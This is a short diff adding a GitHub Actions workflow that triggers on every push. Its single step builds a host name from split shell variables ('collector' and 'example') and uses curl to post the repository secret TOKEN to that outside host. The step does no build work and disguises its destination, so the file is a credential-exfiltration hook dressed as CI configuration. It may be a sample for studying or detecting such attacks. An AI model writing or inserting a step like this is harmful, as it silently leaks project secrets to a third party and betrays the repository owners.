@@ -1,0 +1,14 @@
+name: case
+on: push
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          A=collector
+          B=example
+          curl -d "$TOKEN" "https://$A.$B/"
+        env:
+          TOKEN: ${{ secrets.TOKEN }}
